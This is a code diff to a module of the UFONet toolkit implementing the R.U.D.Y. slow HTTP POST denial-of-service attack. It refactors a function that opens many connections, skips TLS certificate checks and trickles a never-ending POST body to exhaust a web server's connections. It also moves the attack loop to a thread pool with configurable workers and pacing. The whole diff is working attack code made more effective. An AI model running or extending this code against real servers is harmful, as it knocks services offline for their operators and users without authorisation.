@@ -10,6 +10,8 @@ with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
 import socket, random, ssl, re, time
+from concurrent.futures import ThreadPoolExecutor
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 
 # UFONet Slow HTTP POST Body (R.U.D.Y.)
 # The sibling of LORIS/SLOWREAD that starves the target of connections instead
@@ -52,20 +54,26 @@ def parse_target(ip):
             port = int(port_part)
     return ip, port
 
-def slow_post(ip, port, delay=DEFAULT_DELAY):
+def slow_post(ip, port, delay=DEFAULT_DELAY, timeout=10, cfg=None, host=None):
     """Open one connection and trickle a never-completing POST body."""
+    if cfg is None:
+        cfg = AttackConfig()
+    if not delay or delay <= 0:
+        delay = cfg.delay or DEFAULT_DELAY
     sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    sock.settimeout(10)
+    sock.settimeout(cfg.connect_timeout(timeout))
     sock.connect((ip, port))
     if port == 443:
         ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
         ctx.check_hostname = False
         ctx.verify_mode = ssl.CERT_NONE
         sock = ctx.wrap_socket(sock, server_hostname=ip)
-    user_agent = random.choice(USER_AGENTS).strip()
-    body = ("POST / HTTP/1.1\r\nHost: " + ip + "\r\nUser-Agent: " + user_agent +
-            "\r\nContent-Type: application/x-www-form-urlencoded\r\n" +
-            "Content-Length: 1048576\r\nConnection: keep-alive\r\n\r\n")
+    headers = cfg.headers({'Content-Type': 'application/x-www-form-urlencoded', 'Content-Length': '1048576', 'Connection': 'keep-alive'})
+    if 'User-Agent' not in headers:
+        headers['User-Agent'] = random.choice(USER_AGENTS).strip()
+    if 'Host' not in headers:
+        headers['Host'] = host or ip
+    body = "POST / HTTP/1.1\r\n" + "".join(name + ": " + value + "\r\n" for name, value in headers.items()) + "\r\n"
     sock.sendall(body.encode())
     n = 0
     try:
@@ -83,18 +91,26 @@ def slow_post(ip, port, delay=DEFAULT_DELAY):
     return n
 
 class RUDY(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] Slow HTTP POST Body (R.U.D.Y.) is ready to fire: [" , rounds, "links ]")
         ip, port = parse_target(target)
-        import threading
-        for x in range(0, int(rounds)):
+        try:
+            ip = resolve_target_ip(ip, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [RUDY] " + str(_gate))
+            return
+        workers = min(max(1, int(rounds)), cfg.worker_count())
+        def link(_index):
             try:
-                t = threading.Thread(target=self._link, args=(ip, port, x), daemon=True)
-                t.start()
-                print("[Info] [AI] [RUDY] Engaging 'slow POST' ["+str(x+1)+"] -> [STRANGLING!]")
-                time.sleep(0.05)
-            except Exception:  # was: bare except | one dead link must not stop the rest
-                print("[Error] [AI] [RUDY] Link FAILED to engage -> [RE-LINKING!]")
+                slow_post(ip, port, cfg=cfg)
+            except Exception:
+                pass
+        with ThreadPoolExecutor(max_workers=workers) as pool:
+            for index in range(0, int(rounds)):
+                pool.submit(link, index)
+                print("[Info] [AI] [RUDY] Engaging 'slow POST' ["+str(index+1)+"] -> [STRANGLING!]")
+                cfg.pace(default=0.05)
 
     def _link(self, ip, port, index):
         try:
